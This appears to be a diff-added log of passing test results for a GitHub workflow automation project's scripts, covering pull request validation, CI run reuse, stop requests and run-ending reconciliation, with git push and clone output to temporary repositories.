+(pass) an ordinary pull request > is not ordinary when the release it was cut from could not be read [21.80ms]
+[verify-update-overwrite] the branch was cut from v0.42.1, and the tree names v0.43.0
+(pass) an ordinary pull request > is not ordinary when neither branch names the release the tree does [21.00ms]
+[verify-update-overwrite] the branch was cut from v0.42.1, and the tree names v0.43.0
+(pass) an ordinary pull request > leaves a genuine update an update [24.24ms]
+(pass) which paths are compared > the code that runs is machinery, and the project's own files are not [0.08ms]
+(pass) the script > writes why a release could not be read and exits refused [43.33ms]
+(pass) the script > an ordinary branch cut before the newest release is answered ordinary, from the pull request's own base [64.13ms]
+(pass) the script > a base branch that cannot be read is logged, and the default branch's comparison decides [55.50ms]
+
+src/entrypoints/machinery/dispatch-pr-validation.test.ts:
+To /tmp/atomaton-dispatch-validation-mzXRlN/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-dispatch-validation-mzXRlN/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-dispatch-validation-mzXRlN/work'...
+done.
+(pass) dispatch-pr-validation.ts > a branch this repository has is resolved and handed to validation [87.48ms]
+To /tmp/atomaton-dispatch-validation-LOH0LZ/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-dispatch-validation-LOH0LZ/work'...
+done.
+(pass) dispatch-pr-validation.ts > a fork's head is refused, nothing is dispatched, and the person is told [60.86ms]
+To /tmp/atomaton-dispatch-validation-aVI7Sq/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-dispatch-validation-aVI7Sq/work'...
+done.
+(pass) dispatch-pr-validation.ts > a head branch this repository does not have is refused rather than passed on [66.17ms]
+To /tmp/atomaton-dispatch-validation-LzJJas/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-dispatch-validation-LzJJas/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-dispatch-validation-LzJJas/work'...
+done.
+(pass) dispatch-pr-validation.ts > a branch passed in is dispatched as given, without reading the pull request [70.90ms]
+To /tmp/atomaton-dispatch-validation-pNZF7p/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-dispatch-validation-pNZF7p/remote.git
+ * [new branch]      release/v0.24.0 -> release/v0.24.0
+Cloning into '/tmp/atomaton-dispatch-validation-pNZF7p/work'...
+done.
+(pass) dispatch-pr-validation.ts > the release workflow's call -- a branch, no ask, a person asked -- is dispatched [67.98ms]
+(pass) dispatch-pr-validation.ts > a missing number is a usage error, not a resolution [14.65ms]
+
+src/entrypoints/machinery/reconcile-run-ending.test.ts:
+(pass) reconcile-run-ending.ts > a run that posted its ending leaves the thread alone [33.75ms]
+(pass) reconcile-run-ending.ts > a run that claimed and left no ending gets the notice — and the notice IS the ending [88.06ms]
+(pass) reconcile-run-ending.ts > the missing-ending notice names a parent that is parked on the node [111.44ms]
+(pass) reconcile-run-ending.ts > a parent that is not parked is not named — the notice keeps its silence [110.96ms]
+(pass) reconcile-run-ending.ts > a parent that closed is not named either [105.01ms]
+(pass) reconcile-run-ending.ts > a parent whose park was taken again is not named [114.34ms]
+(pass) reconcile-run-ending.ts > a run that claimed and ended green without its ending is settled from the thread [57.60ms]
+(pass) reconcile-run-ending.ts > a closed node gets no settlement, and its labels still come off [51.22ms]
+(pass) reconcile-run-ending.ts > the healed thread stays silent: a second watch for the same run posts nothing [31.80ms]
+(pass) reconcile-run-ending.ts > a newer run's claim stands the notice down [32.07ms]
+(pass) reconcile-run-ending.ts > a newer dispatch marker stands the notice down [32.73ms]
+(pass) reconcile-run-ending.ts > a newer run's takeover of the claimed ask stands the notice down [32.97ms]
+(pass) reconcile-run-ending.ts > no conflict posts the notice over a thread whose ask is on it [87.55ms]
+(pass) reconcile-run-ending.ts > the gates and the judgment are one reading, so no word can land between them [87.85ms]
+(pass) reconcile-run-ending.ts > the checks are never read on this path, so a conclusion on them stands nothing down [89.15ms]
+(pass) reconcile-run-ending.ts > a handover the failed run already settled is not settled again [32.36ms]
+(pass) reconcile-run-ending.ts > another run's record is not this run's settlement [55.42ms]
+(pass) reconcile-run-ending.ts > a waiting ending still releases the label; a hand-off keeps it [145.00ms]
+(pass) reconcile-run-ending.ts > a node that carried no label still gets the waiting-for-person one [88.52ms]
+(pass) reconcile-run-ending.ts > a node that closed takes both labels off and waits for nobody [53.20ms]
+(pass) reconcile-run-ending.ts > a removal is attempted only for a label the read says is on [81.45ms]
+(pass) reconcile-run-ending.ts > a thread past one page still names its ending [31.89ms]
+(pass) reconcile-run-ending.ts > a title that names no node does nothing at all, not even the read [52.96ms]
+(pass) reconcile-run-ending.ts > a run id that cannot be read stays silent — the comparison has nothing to compare [17.71ms]
+(pass) reconcile-run-ending.ts > an entry run that claimed nothing and did not die stays silent [63.78ms]
+(pass) reconcile-run-ending.ts > a run that died before it claimed settles the handover it never took [473.77ms]
+(pass) reconcile-run-ending.ts > the settlement names the parent that is parked on the node [119.98ms]
+(pass) reconcile-run-ending.ts > the same run settled once: a thread carrying the record settles nothing more [33.63ms]
+(pass) reconcile-run-ending.ts > the machinery's own marker is a dispatched run's ask, not this entry run's [32.20ms]
+(pass) reconcile-run-ending.ts > a request placed after the run started is a later turn's, not this run's handover [32.52ms]
+(pass) reconcile-run-ending.ts > a handover another run claimed is that run's, and is not settled [33.55ms]
+(pass) reconcile-run-ending.ts > no start time to compare against settles nothing [32.59ms]
+(pass) reconcile-run-ending.ts > the command's own run — it claimed the command — gets the notice when it dies [62.26ms]
+(pass) reconcile-run-ending.ts > a run that claimed no ask stays silent — another run's claim is not its doing [30.99ms]
+(pass) reconcile-run-ending.ts > a backed-off run's green completion is silence [31.07ms]
+(pass) reconcile-run-ending.ts > a manual-comment run on a pull request keeps the workflow's name and stays silent [17.82ms]
+(pass) reconcile-run-ending.ts > a runner run that never claimed settles the marker its own dispatch created [175.28ms]
+(pass) reconcile-run-ending.ts > a settlement off a closed node is off even for a handover nobody took [55.58ms]
+(pass) reconcile-run-ending.ts > a handover a newer request took over is not settled from outside [35.67ms]
+(pass) reconcile-run-ending.ts > an entry run over an untouched thread stays silent [34.65ms]
+(pass) reconcile-run-ending.ts > a skipped run over a thread asking for nothing stays silent [34.87ms]
+(pass) reconcile-run-ending.ts > an ending whose only evidence is a quotation does not excuse the run [66.67ms]
+(pass) reconcile-run-ending.ts > a thread that cannot be read fails the watch instead of answering no [33.72ms]
+(pass) reconcile-run-ending.ts > a comment GitHub refuses fails the watch: the red run is the signal [63.10ms]
+
+src/entrypoints/machinery/summarize-run.test.ts:
+(pass) summarize-run.ts > the report is the step output, whole and under a delimiter the report cannot close [10.26ms]
+(pass) summarize-run.ts > the one-call refusal is published, so the comment can say the message was not a call [16.10ms]
+(pass) summarize-run.ts > publishes the run's own record, and nothing the thread owns [7.78ms]
+(pass) summarize-run.ts > no merge, and no merge-readiness answer, is read into an output [7.69ms]
+(pass) summarize-run.ts > changed reads the ops log, whatever ended the run [23.46ms]
+
+src/entrypoints/machinery/resolve-issue-branch.test.ts:
+(pass) resolve-issue-branch.ts > an unmerged branch is resumed [23.46ms]
+(pass) resolve-issue-branch.ts > a branch whose own tip a pull request landed is not resumed [24.82ms]
+(pass) resolve-issue-branch.ts > a branch that moved on after a pull request from it merged is resumed [22.84ms]
+(pass) resolve-issue-branch.ts > a branch whose tip is the merge commit a pull request from it created is not resumed [24.56ms]
+(pass) resolve-issue-branch.ts > an unreadable branch list starts on the base and says so [19.08ms]
+(pass) resolve-issue-branch.ts > an issue with no branch of its own starts on the base [18.40ms]
+
+src/entrypoints/machinery/resolve-resume-agent.test.ts:
+(pass) resolve-resume-agent.ts > takes the agent from the most recent comment that names one [0.22ms]
+(pass) resolve-resume-agent.ts > skips comments that name no agent [0.48ms]
+(pass) resolve-resume-agent.ts > finds nothing on an issue no agent has run on [0.06ms]
+(pass) resolve-resume-agent.ts > falls back to the request when the run left no result comment [0.06ms]
+(pass) resolve-resume-agent.ts > the newest record wins, whichever kind it is [0.03ms]
+(pass) resolve-resume-agent.ts > the notice quoting a removed comment does not name the next agent [0.04ms]
+(pass) resolve-resume-agent.ts under `!resume` > a thread that could not be read is a warning, not a 'found no previous run' [18.91ms]
+(pass) resolve-resume-agent.ts under `!resume` > a thread that was read and names an agent resumes it, and says nothing on the issue [19.60ms]
+(pass) resolve-resume-agent.ts under `!resume` > a thread that was read and names nobody reports it [27.06ms]
+
+src/entrypoints/machinery/aggregate-sub-issues.test.ts:
+(pass) aggregate-sub-issues.ts > posts a progress comment and returns early when siblings remain open [65.17ms]
+(pass) aggregate-sub-issues.ts > edits the child's report instead of posting a second comment when the report is there [65.51ms]
+
+src/entrypoints/machinery/verify-followed-definitions.test.ts:
+(pass) what the release's own verifier said about a tree > an empty report from an exit 0 is a tree that holds together [0.22ms]
+(pass) what the release's own verifier said about a tree > its problems are the problems, one per line [0.06ms]
+(pass) what the release's own verifier said about a tree > a check that could not be performed is a failure, and says why [0.06ms]
+(pass) what the release's own verifier said about a tree > an exit that is not the interface's is reported as what it is [0.05ms]
+(pass) what the release's own verifier said about a tree > an exit 0 that wrote nothing is not a pass [0.04ms]
+(pass) what the release's own verifier said about a tree > an exit 1 that said nothing is not a pass either [0.04ms]
+(pass) what the release's own verifier said about a tree > a release that names no entry is a failure, not a tree with nothing to judge [0.03ms]
+(pass) what the release's own verifier said about a tree > no overwrite commit is a failure, not a run against the head's copy [0.03ms]
+(pass) what the release's own verifier said about a tree > bytes that could not be produced are reported rather than run [0.03ms]
+(pass) the runner, over a repository with an overwrite commit > the release's entry runs, and a consistent tree is exit 0 with an empty report [25.95ms]
+(pass) the runner, over a repository with an overwrite commit > its problem is exit 1, and the line is the report [25.80ms]
+(pass) the runner, over a repository with an overwrite commit > a head that rewrote the verifier cannot choose the verdict [31.31ms]
+(pass) the runner, over a repository with an overwrite commit > a head that broke its verifier does not turn a consistent tree red [30.71ms]
+(pass) the runner, over a repository with an overwrite commit > a commit the clone does not hold is a refusal naming it, never a pass [16.93ms]
+(pass) the runner, over a repository with an overwrite commit > a tree the proved commit does not carry the entry in is a refusal naming it [25.19ms]
+(pass) the runner, over a repository with an overwrite commit > a revision that is not a commit id is refused before it reaches a command line [15.89ms]
+(pass) the runner, over a repository with an overwrite commit > a program that crashed is exit 1 with the reason in the report [24.50ms]
+(pass) the runner, over a repository with an overwrite commit > a program that exited 0 and wrote nothing is exit 1 [24.53ms]
+(pass) the runner, over a repository with an overwrite commit > the tree under judgement is what the entry is pointed at [24.56ms]
+
+src/entrypoints/machinery/check-sub-issue-closure.test.ts:
+(pass) check-sub-issue-closure.ts > detects a sub-issue and reports its parent [13.45ms]
+(pass) check-sub-issue-closure.ts > reports is_sub_issue=false when GitHub says the issue has no parent [13.12ms]
+(pass) check-sub-issue-closure.ts > does not ask whether a merged PR closed the issue, and writes no closed_via_pr [13.03ms]
+(pass) check-sub-issue-closure.ts > a parent that could not be read fails rather than passing as 'not a sub-issue' [13.16ms]
+
+src/entrypoints/machinery/watch-for-stop.test.ts:
+(pass) watch-for-stop.ts > finds a stop request posted after the run started [0.06ms]
+(pass) watch-for-stop.ts > ignores a stop request from an earlier run [0.02ms]
+(pass) watch-for-stop.ts > ignores ordinary comments [0.01ms]
+(pass) watch-for-stop.ts > acts on a request whose timestamp cannot be read [0.02ms]
+(pass) watch-for-stop.ts > a stop tag a person wrote is not a request [0.02ms]
+(pass) watch-for-stop.ts > the machinery's receipt is a request [0.02ms]
+(pass) watch-for-stop.ts > nothing at all is not a stop
+(pass) watch-for-stop.ts > a stop tag inside a quoted notice is not a stop request [0.04ms]
+(pass) watch-for-stop.ts > a stop tag in a notice's own prose is a request, even when it quotes [0.03ms]
+(pass) stopRequestedSince > finds a stop written on the second page of the delta [22.39ms]
+(pass) stopRequestedSince > a second page with no stop on it is not a stop [22.34ms]
+(pass) stopRequestedSince > a failed read is not a stop [19.96ms]
+
+src/entrypoints/machinery/inject-callees-notice.test.ts:
+(pass) inject-callees-notice.ts > names the people a run may call, and which one owns the work [7.75ms]
+(pass) inject-callees-notice.ts > says there is nobody to call when there is nobody [7.37ms]
+(pass) inject-callees-notice.ts > says there is nobody to call when the list is missing [7.36ms]
+
+src/entrypoints/machinery/validate-pull-request.test.ts:
+(pass) pickDispatchedRun > finds the run dispatched for this commit [0.08ms]
+(pass) pickDispatchedRun > ignores a run for a different commit on the same branch [0.02ms]
+(pass) pickDispatchedRun > ignores runs that predate the dispatch
+(pass) pickDispatchedRun > ignores runs from other events [0.02ms]
+(pass) pickDispatchedRun > takes the newest when a commit was validated more than once [0.02ms]
+(pass) pickDispatchedRun > reports a run that is still going rather than hiding it [0.02ms]
+(pass) pickDispatchedRun > finds a run dispatched from the default branch, which names the head in its title [0.01ms]
+(pass) pickDispatchedRun > ignores a default-branch dispatch that names a different head [0.01ms]
+(pass) findReusableCiRun > finds a completed run for this commit and workflow [0.09ms]
+(pass) findReusableCiRun > finds a run that is still going, so it can be waited for [0.02ms]
+(pass) findReusableCiRun > ignores a run for a different commit [0.01ms]
+(pass) findReusableCiRun > ignores a run of a different workflow [0.01ms]
+(pass) findReusableCiRun > ignores a held pull_request run on the same commit [0.01ms]
+(pass) findReusableCiRun > reuses a green pull_request run for this commit [0.02ms]
+(pass) findReusableCiRun > does not reuse a failed run, whichever event produced it [0.03ms]
+(pass) findReusableCiRun > reuses a run that passed without running [0.03ms]
+(pass) findReusableCiRun > ignores a cancelled run [0.01ms]
+(pass) findReusableCiRun > does not wait for a pull_request run in flight
+(pass) findReusableCiRun > prefers a concluded run to one still going, whichever is newer [0.02ms]
+(pass) findReusableCiRun > waits for a run in flight when the only concluded run failed [0.01ms]
+(pass) findReusableCiRun > takes the newest when the commit has several runs [0.02ms]
+(pass) notifyCiWaiting, through the whole script > a reused run posts nothing [85.26ms]
+(pass) notifyCiWaiting, through the whole script > green with nobody named reports the hand-over to a person [86.13ms]
+(pass) notifyCiWaiting, through the whole script > the first green verdict after the pull request opens routes to the body's line [112.36ms]
+(pass) notifyCiWaiting, through the whole script > a red verdict reports no hand-over, so the label write cannot loop [10130.44ms]
+(pass) notifyCiWaiting, through the whole script > a run that never reported reports no hand-over [10145.01ms]
+(pass) notifyCiWaiting, through the whole script > a green pull_request run on the head is reused instead of dispatched again [87.63ms]
+(pass) notifyCiWaiting, through the whole script > a held pull_request run is not a verdict and does not block a dispatch [10138.18ms]
+(pass) notifyCiWaiting, through the whole script > a run dispatched by this validation is announced, with its run URL [10150.31ms]
+(pass) notifyCiWaiting, through the whole script > CI is dispatched from the default branch, with the head commit as its input [10146.21ms]
+(pass) notifyCiWaiting, through the whole script > a default branch that does not declare the input fails the check instead of dispatching at the branch [97.92ms]
+(pass) notifyCiWaiting, through the whole script > a declaration that cannot be read ends the run with exit 2 and writes nothing [48.10ms]
+(pass) notifyCiWaiting, through the whole script > a deliverable that could not be checked writes failing checks and says why [90.82ms]
+(pass) notifyCiWaiting, through the whole script > what the producer writes for a tree it cannot check is what the verdict script reads [108.16ms]
+(pass) notifyCiWaiting, through the whole script > a check that ran says nothing about itself [10134.20ms]
+(pass) notifyCiWaiting, through the whole script > an exempted update pull request goes on to CI without the deliverable check [10146.06ms]
+(pass) notifyCiWaiting, through the whole script > an exempted update reads its own history for the follow-up, and refuses rather than opening one [10151.99ms]
+(pass) notifyCiWaiting, through the whole script > a green verdict on an exempted update says the deliverable check did not run [95.96ms]
+(pass) notifyCiWaiting, through the whole script > a machinery that is not the release's is a red verdict naming the paths [104.33ms]
+(pass) notifyCiWaiting, through the whole script > the release's own check finding a problem is a red verdict, and CI is not asked for [111.92ms]
+(pass) notifyCiWaiting, through the whole script > a run already going for this commit is announced, with its run URL [10133.89ms]
+(pass) notifyCiWaiting, through the whole script > the same run asked for by an agent posts no waiting comment [10143.85ms]
+(pass) notifyCiWaiting, through the whole script > a no-conclusion brief names the run that is still going [10145.74ms]
+(pass) notifyCiWaiting, through the whole script > a conclusion that lands a moment after the status decides the verdict [20162.70ms]
+(pass) notifyCiWaiting, through the whole script > a run that completed without a conclusion is named, not denied [30175.94ms]
